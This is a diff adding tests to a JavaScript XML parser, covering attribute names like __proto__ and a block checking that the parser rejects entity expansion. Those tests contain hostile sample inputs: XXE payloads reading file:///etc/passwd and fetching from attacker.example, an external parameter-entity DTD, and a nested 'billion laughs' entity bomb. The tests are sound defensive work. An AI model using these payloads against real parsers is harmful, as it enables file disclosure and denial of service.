@@ -249,6 +249,21 @@ describe("parseDocument attributes", () => {
 	test("fails on a repeated attribute", () => {
 		expect(parseError(`<r a="1" a="2"/>`)).toBe("Attribute a redefined");
 	});
+
+	test("keeps attributes named like an object's own members", () => {
+		let root = parseRoot(`<r constructor="c" toString="t" __proto__="p"/>`);
+
+		expect(Object.entries(root.attributes ?? {})).toEqual([
+			["constructor", "c"],
+			["toString", "t"],
+			["__proto__", "p"],
+		]);
+		expect(Object.getPrototypeOf(root.attributes)).toBe(Object.prototype);
+	});
+
+	test("fails on a repeated attribute named like an object's own member", () => {
+		expect(parseError(`<r __proto__="1" __proto__="2"/>`)).toBe("Attribute __proto__ redefined");
+	});
 });
 
 describe("parseDocument ignorable constructs", () => {
@@ -355,5 +370,50 @@ describe("parseDocument, preserving whitespace", () => {
 		expect(parseRoot("<r>\n\t<t>x</t>\n</r>").children).toEqual([
 			{ name: "t", attributes: {}, children: ["x"] },
 		]);
+	});
+});
+
+describe("parseDocument entity safety", () => {
+	test("never expands an entity a doctype declares", () => {
+		expect(parseError(`<!DOCTYPE r [<!ENTITY x "boom">]><r>&x;</r>`)).toBe("entity not found:&x;");
+	});
+
+	test("never resolves an external entity", () => {
+		let source = `<!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>`;
+
+		expect(parseError(source)).toBe("entity not found:&xxe;");
+	});
+
+	test("never resolves an external entity named in an attribute", () => {
+		let source = `<!DOCTYPE r [<!ENTITY xxe SYSTEM "https://attacker.example/x">]><r a="&xxe;"/>`;
+
+		expect(parseError(source)).toBe("entity not found:&xxe;");
+	});
+
+	test("refuses nested entity declarations at their first reference", () => {
+		let declarations = Array.from(
+			{ length: 10 },
+			(_, level) => `<!ENTITY l${level + 1} "${`&l${level};`.repeat(10)}">`,
+		).join("");
+		let source = `<!DOCTYPE r [<!ENTITY l0 "lol">${declarations}]><r>&l10;</r>`;
+
+		expect(parseError(source)).toBe("entity not found:&l10;");
+	});
+
+	test("ignores parameter entities and an external DTD subset", () => {
+		let source = `<!DOCTYPE r SYSTEM "https://attacker.example/r.dtd" [<!ENTITY % p SYSTEM "https://attacker.example/p">%p;]><r>x</r>`;
+
+		expect(parseRoot(source)).toEqual({ name: "r", attributes: {}, children: ["x"] });
+	});
+
+	test("decodes a reference once, so its result is never read as markup or a reference", () => {
+		expect(parseRoot("<r>&amp;lt;b&amp;gt; &#38;amp; &lt;t&gt;</r>").children).toEqual([
+			"&lt;b&gt; &amp; <t>",
+		]);
+		expect(parseRoot(`<r a="&amp;quot;&#60;x/&#62;"/>`).attributes).toEqual({ a: "&quot;<x/>" });
+	});
+
+	test("leaves a doctype declaring a predefined name without effect", () => {
+		expect(parseRoot(`<!DOCTYPE r [<!ENTITY lt "boom">]><r>&lt;</r>`).children).toEqual(["<"]);
 	});
 });
